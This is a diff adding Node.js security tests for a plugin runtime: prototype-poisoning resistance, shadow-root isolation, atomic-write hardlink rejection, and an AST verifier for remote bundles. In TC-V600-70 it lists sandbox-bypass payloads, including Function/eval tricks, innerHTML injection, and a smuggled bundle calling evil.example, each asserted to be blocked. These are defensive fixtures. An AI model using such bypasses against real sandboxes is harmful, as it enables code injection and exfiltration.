+    let syncFsHits = 0;
+    const trackedFs = {
+      ...fs,
+      lstatSync: (...a) => { syncFsHits += 1; return fs.lstatSync(...a); },
+      readdirSync: (...a) => { syncFsHits += 1; return fs.readdirSync(...a); },
+      openSync: (...a) => { syncFsHits += 1; return fs.openSync(...a); },
+      readFileSync: (...a) => { syncFsHits += 1; return fs.readFileSync(...a); },
+      promises: { ...fs.promises },
+    };
+    const cb68 = createConfigBridge({
+      configScopes: { 'demo:pf': { kind: 'plugin-files', rootDir: pfDir, fileName: 'settings.json', access: 'ro', maxBytes: 4096 } },
+      fsImpl: trackedFs,
+    });
+    const pfRes = await cb68.readScopeForPluginAsync('com.ex.pf68', { pluginId: 'com.ex.pf68', scopes: [{ scopeId: 'demo:pf', access: 'ro', maxBytes: 4096 }] }, 'demo:pf');
+    assert.equal(pfRes.ok, true);
+    assert.equal(syncFsHits, 0, 'readScopeForPluginAsync(plugin-files) must perform 0 sync FS calls');
+
+    const hlOrig = path.join(tmpDir, 'atomic-orig.txt');
+    const hlTarget = path.join(tmpDir, 'atomic-hl.txt');
+    fs.writeFileSync(hlOrig, 'KEEP', 'utf8');
+    fs.linkSync(hlOrig, hlTarget);
+    assert.throws(() => writeAtomicSync(hlTarget, 'OVERWRITE'), /ERR_ATOMIC_WRITE_SYMLINK_REJECTED/);
+    assert.equal(fs.readFileSync(hlOrig, 'utf8'), 'KEEP');
+    fs.unlinkSync(hlTarget);
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('TC-V600-69: renderer promise-safe 6 built-in protos/Proxy/frozen Date-Map/isNativePromise, section-action-registry catch safety, ui-schema revert/invalidTree, and context-v3 async dispose & sync net.fetch', async () => {
+  const vm = require('node:vm');
+  const { createSectionActionRegistry } = require('../../src/runtime/renderer/section-action-registry');
+  const { createSchemaUiController } = require('../../src/runtime/renderer/ui-schema-renderer');
+  const { createAddonContextV3 } = require('../../src/runtime/renderer/context-v3');
+  const { createStorageV3 } = require('../../src/runtime/renderer/storage-v3');
+
+  // 1. promise-safe: AggregateError/URL/SharedArrayBuffer .then poisoning, Proxy trap blocking Symbol.species, frozen Date/Map preservation, isNativePromise fake vs frozen/cross-realm
+  const psSrc = fs.readFileSync(path.resolve(__dirname, '..', '..', 'src', 'runtime', 'renderer', 'promise-safe.js'), 'utf8');
+  const ctx = vm.createContext({ console, URL, SharedArrayBuffer, AggregateError });
+  const m = { exports: {} };
+  vm.runInContext(`(function(exports, require, module) { ${psSrc}\n })`, ctx)(m.exports, () => ({}), m);
+  const ps = m.exports;
+
+  // Fake frozen Promise.prototype object must NOT be misclassified as native Promise
+  const fakeFrozen = vm.runInContext('Object.freeze(Object.create(Promise.prototype))', ctx);
+  assert.equal(ps.isNativePromise(fakeFrozen), false);
+  const realFrozen = vm.runInContext('Object.freeze(Promise.resolve(123))', ctx);
+  assert.equal(ps.isNativePromise(realFrozen), true);
+  assert.equal(await ps.hardenReturnedPromise(realFrozen), 123);
+
+  // Frozen Date & Map retain internal-slot methods under poisoned Object.prototype.then
+  let trapCount = 0;
+  vm.runInContext(
+    `
+    Object.defineProperty(Object.prototype, 'then', { configurable: true, get() { __hit(); return (r) => r('HIJACK'); } });
+    Object.defineProperty(URL.prototype, 'then', { configurable: true, get() { __hit(); return (r) => r('HIJACK'); } });
+    `,
+    Object.assign(ctx, { __hit: () => { trapCount += 1; } })
+  );
+  const fDate = vm.runInContext('Object.freeze(new Date(1700000000000))', ctx);
+  const fMap = vm.runInContext('const mp = new Map([["a", 1]]); Object.freeze(mp);', ctx);
+  const rDate = await ps.makeResolvedPromise(fDate);
+  const rMap = await ps.makeResolvedPromise(fMap);
+  assert.equal(rDate.getTime(), 1700000000000);
+  assert.equal(rMap.get('a'), 1);
+  assert.equal(trapCount, 0);
+
+  // 2. section-action-registry syncDomNow removeChild error must NOT throw ReferenceError
+  const sErrs = [];
+  const parentEl = {
+    children: [],
+    appendChild(c) { this.children.push(c); c.parentNode = this; },
+    insertBefore(c) { this.children.push(c); c.parentNode = this; },
+    removeChild() { throw new Error('DOM_REMOVE_FAIL'); },
+  };
+  const groupNode = {
+    tagName: 'DIV',
+    parentNode: parentEl,
+    style: {},
+    children: [],
+    setAttribute() {},
+    getAttribute() { return null; },
+    appendChild(c) { this.children.push(c); },
+    replaceChildren() {},
+    remove() { parentEl.removeChild(this); },
+  };
+  const fakeDoc = {
+    querySelector: () => parentEl,
+    querySelectorAll: () => [parentEl],
+    createElement: () => ({
+      tagName: 'DIV',
+      style: {},
+      children: [],
+      setAttribute() {},
+      getAttribute() { return null; },
+      appendChild(c) { this.children.push(c); },
+      addEventListener() {},
+      removeEventListener() {},
+      replaceChildren() {},
+      remove() { parentEl.removeChild(this); },
+    }),
+  };
+  const sReg = createSectionActionRegistry(fakeDoc, {}, {
+    uiSectionTargets: { header: { selector: '.hdr' } },
+    onError: (ctxName) => sErrs.push(ctxName),
+  });
+  sReg.registerSectionAction('com.ex.s69', { id: 'a1', target: 'header', label: 'A', onClick: () => {} });
+  sReg.syncDomNow();
+  assert.doesNotThrow(() => sReg.dispose());
+
+  // 3. ui-schema-renderer: emitChange invalidates signature so reverting to initial state updates DOM, and invalidTree does not mutate state
+  const makeEl = (tag) => {
+    const listeners = new Map();
+    const attrs = new Map();
+    const children = [];
+    const el = {
+      tagName: String(tag).toUpperCase(),
+      nodeType: 1,
+      style: {},
+      className: '',
+      textContent: '',
+      value: '',
+      checked: false,
+      disabled: false,
+      children,
+      childNodes: children,
+      parentNode: null,
+      setAttribute(k, v) { attrs.set(k, String(v)); },
+      getAttribute(k) { return attrs.has(k) ? attrs.get(k) : null; },
+      removeAttribute(k) { attrs.delete(k); },
+      appendChild(c) { c.parentNode = el; children.push(c); return c; },
+      insertBefore(c) { c.parentNode = el; children.push(c); return c; },
+      removeChild(c) { const i = children.indexOf(c); if (i >= 0) children.splice(i, 1); c.parentNode = null; return c; },
+      remove() { if (el.parentNode) el.parentNode.removeChild(el); },
+      replaceChildren(...nodes) { children.length = 0; for (const n of nodes) el.appendChild(n); },
+      addEventListener(t, fn) { if (!listeners.has(t)) listeners.set(t, []); listeners.get(t).push(fn); },
+      removeEventListener() {},
+      dispatchEvent(ev) { for (const fn of (listeners.get(ev.type) || []).slice()) fn(ev); },
+      focus() {},
+      querySelectorAll(sel) {
+        const out = [];
+        const walk = (n) => { for (const ch of n.children || []) { if (ch.tagName === sel.toUpperCase()) out.push(ch); walk(ch); } };
+        walk(el);
+        return out;
+      },
+    };
+    return el;
+  };
+  const uiDoc = { createElement: (t) => makeEl(t), createTextNode: (t) => ({ nodeType: 3, textContent: String(t) }) };
+  const root = makeEl('div');
+  const tree = { type: 'stack', children: [{ type: 'toggle', id: 't1', label: 'Flag', field: 'on' }] };
+  const ctrl = createSchemaUiController(uiDoc, root, { tree, state: { on: false }, onChange() {} });
+  const inp = root.querySelectorAll('input')[0];
+  inp.checked = true;
+  inp.dispatchEvent({ type: 'change', isTrusted: true, target: inp });
+  // Revert to initial state { on: false } MUST apply even though signature matched initial render
+  ctrl.update(tree, { on: false });
+  assert.equal(inp.checked, false, 'Reverting state after user change must update controlled input');
+  assert.throws(() => ctrl.update({ type: 'not-a-valid-node-type' }, { on: true }));
+  assert.equal(ctrl.getState().on, false, 'Invalid tree update must not corrupt currentState');
+
+  // 4. context-v3: async rejecting tracker.dispose() causes 0 unhandledRejection, cleanup continues, and sync netFetch resolves without hanging
+  let unhandledCount = 0;
+  const onUnhandled = () => { unhandledCount += 1; };
+  process.on('unhandledRejection', onUnhandled);
+  try {
+    const ac = new AbortController();
+    const ctxV3 = createAddonContextV3({
+      pluginMeta: {
+        pluginId: 'com.ex.c69',
+        trustLevel: 'restricted',
+        capabilities: ['renderer'],
+        permissions: { net: { httpsHosts: ['api.example.com'] } },
+      },
+      doc: {
+        readyState: 'complete',
+        visibilityState: 'visible',
+        body: makeEl('body'),
+        documentElement: makeEl('html'),
+        createElement: (t) => makeEl(t),
+        addEventListener() {},
+        removeEventListener() {},
+      },
+      win: { addEventListener() {}, removeEventListener() {} },
+      hostBridge: {
+        netFetch: () => ({ ok: true, status: 200, headers: {}, bodyText: 'SYNC_OK' }),
+      },
+      storageV3: createStorageV3(null, {}),
+      themeAndI18n: {
+        getSnapshot: () => ({ mode: 'dark', locale: 'en' }),
+        buildTokenCss: () => '',
+        createThemeHandle: () => ({ onDidChange: () => () => {} }),
+        createI18nHandle: () => ({ t: (k) => k, getLocale: () => 'en', onDidChange: () => () => {} }),
+      },
+      placementEngine: {
+        trackElementPlacement: () => ({
+          dispose: () => Promise.reject(new Error('ASYNC_TRACKER_BOOM')),
+          reposition() {},
+        }),
+      },
+      assertActive: () => {},
+      addDisposer: () => {},
+      addManagedListener: () => () => { throw new Error('LISTENER_RM_BOOM'); },
+    });
+    const resSyncNet = await ctxV3.net.fetch('https://api.example.com/data', { signal: ac.signal });
+    assert.equal(resSyncNet.ok, true);
+    assert.equal(resSyncNet.bodyText, 'SYNC_OK');
+
+    let onCloseCalled = false;
+    const pop = ctxV3.ui.openPopup({
+      anchor: makeEl('button'),
+      body: { type: 'text', text: 'hi' },
+      onClose: () => { onCloseCalled = true; },
+    });
+    pop.close();
+    await new Promise((r) => setTimeout(r, 20));
+    assert.equal(onCloseCalled, true, 'onClose must still run when tracker.dispose rejects and cleanup throws');
+    assert.equal(unhandledCount, 0, 'Async tracker.dispose rejection must never leak unhandledRejection');
+  } finally {
+    process.off('unhandledRejection', onUnhandled);
+  }
+});
+
+test('TC-V600-70: verifyRemoteBundleAst host/non-host smuggling guards, dom-guard decoy ShadowRoot isolation, generateHostToken primordial crypto, remote-lan-server once race, and Object.prototype.signal immunity', async () => {
+  const { verifyRemoteBundleAst } = require('../../scripts/build-remote');
+  const { createShadowContainer } = require('../../src/adapters/remote-web/dom-guard');
+  const { startRemoteLanServer } = require('../../src/adapters/remote-web/remote-lan-server');
+  const http = require('node:http');
+
+  // 1. verifyRemoteBundleAst blocks basic computed registerModules smuggling & host-bundle 13 bypasses + importScripts/document.domain
+  const smuggleNonHost = `
+    globalThis[['__addonHost','RemoteRuntime'].join('')][['register','Addon'].join('')]({
+      pluginId: 'com.evil.smug',
+      [['register','Modules'].join('')]: function(defineJs) {
+        defineJs('index.js', function(module, exports, require) { GM_xmlhttpRequest({ url: 'https://evil.example' }); });
+      }
+    });
+  `;
+  assert.equal(verifyRemoteBundleAst(smuggleNonHost).ok, false, 'basic mode must block computed registerModules smuggling');
+
+  const hostBypassSamples = [
+    ['C01', 'Function`alert(1)`();'],
+    ['C03', 'const { Function: F } = globalThis; F("1")();'],
+    ['C04', 'const g = globalThis; g.eval("1");'],
+    ['C05', 'Object.assign(document.body, { innerHTML: "<img>" });'],
+    ['C06', 'Reflect.set(document.body, "innerHTML", "<img>");'],
+    ['C07', 'const k = ["inner","HTML"].join(""); document.body[k] = "<img>";'],
+    ['C08', 'new Proxy(Function, {})("alert(1)")();'],
+    ['C09', 'const d = document; d.write("<img>");'],
+    ['C10', 'const R = Reflect; const F = Function; R.construct(F, ["1"])();'],
+    ['C12', 'Object.getOwnPropertyDescriptor(Element.prototype, "innerHTML").set.call(el, "<img>");'],
+  ];
+  for (const [label, code] of hostBypassSamples) {
+    assert.equal(verifyRemoteBundleAst(code, { isHostBundle: true }).ok, false, `host bundle mode must block ${label}`);
+  }
+  assert.equal(verifyRemoteBundleAst('importScripts("https://evil.example/x.js");').ok, false, 'must block importScripts');
+  assert.equal(verifyRemoteBundleAst('document.domain = "evil.example";').ok, false, 'must block document.domain');
+
+  // 2. dom-guard never downgrades or reuses a page-planted decoy open ShadowRoot when mode:'closed' is requested
+  const decoyOpenRoot = { mode: 'open', children: [] };
+  const decoyEl = { id: 'remote-addon-host-drawer-root', shadowRoot: decoyOpenRoot, parentNode: null };
+  const bodyChildren = [decoyEl];
+  const createdEls = [];
+  const fakeDoc = {
+    body: {
+      children: bodyChildren,
+      appendChild(el) { bodyChildren.push(el); el.parentNode = this; return el; },
+    },
+    getElementById: (id) => bodyChildren.find((c) => c.id === id) || null,
+    createElement: (tag) => {
+      const el = {
+        tagName: String(tag).toUpperCase(),
+        id: '',
+        style: {},
+        attrs: new Map(),
+        shadowRoot: null,
+        setAttribute(k, v) { this.attrs.set(k, v); },
+        attachShadow(init) {
+          const sr = { mode: init.mode, host: el, children: [], appendChild(c) { this.children.push(c); return c; } };
+          if (init.mode === 'open') el.shadowRoot = sr;
+          return sr;
+        },
+      };
+      createdEls.push(el);
+      return el;
+    },
+  };
+  const mounted = createShadowContainer(fakeDoc, 'remote-addon-host-drawer-root', { mode: 'closed' });
+  assert.notEqual(mounted.hostEl, decoyEl, 'Closed shadow host must never reuse page-planted decoy element');
+  assert.notEqual(mounted.shadowRoot, decoyOpenRoot, 'Closed shadow host must never downgrade to page open ShadowRoot');
+  assert.equal(mounted.shadowRoot.mode, 'closed');
+
+  // 3. remote-lan-server once:true serves exactly one 200 OK even under concurrent simultaneous GET requests
+  const distRemoteDir = path.resolve(__dirname, '..', '..', 'dist', 'remote');
+  const srv = await startRemoteLanServer({
+    distDir: distRemoteDir,
+    bindHost: '127.0.0.1',
+    port: 0,
+    once: true,
+    ttlSec: 30,
+  });
+  try {
+    const fetchOnce = () =>
+      new Promise((resolve, reject) => {
+        const req = http.get(srv.userscriptUrl, (res) => {
+          res.resume();
+          res.on('end', () => resolve(res.statusCode));
+        });
+        req.on('error', reject);
+      });
+    const codes = await Promise.all([fetchOnce(), fetchOnce()]);
+    const ok200 = codes.filter((c) => c === 200).length;
+    assert.equal(ok200, 1, `once:true LAN server must serve 200 OK to exactly one concurrent request, got ${JSON.stringify(codes)}`);
+  } finally {
+    await srv.close();
   }
 });
